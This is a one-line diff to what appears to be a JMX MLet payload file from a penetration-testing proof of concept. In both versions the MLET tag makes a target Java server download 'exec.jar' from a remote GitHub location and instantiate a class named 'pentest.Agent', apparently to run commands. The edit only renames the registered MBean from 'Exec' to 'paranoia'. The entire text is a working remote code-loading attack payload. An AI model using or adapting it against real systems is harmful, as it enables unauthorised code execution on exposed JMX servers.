@@ -1,1 +1,1 @@
-<MLET CODE="pentest.Agent" ARCHIVE="exec.jar" CODEBASE="https://raw.githubusercontent.com/VictorGardu/pocMBean/refs/heads/main/" NAME="DefaultDomain:type=Exec,id=ok"></MLET>
+<MLET CODE="pentest.Agent" ARCHIVE="exec.jar" CODEBASE="https://raw.githubusercontent.com/VictorGardu/pocMBean/refs/heads/main/" NAME="DefaultDomain:type=paranoia,id=ok"></MLET>
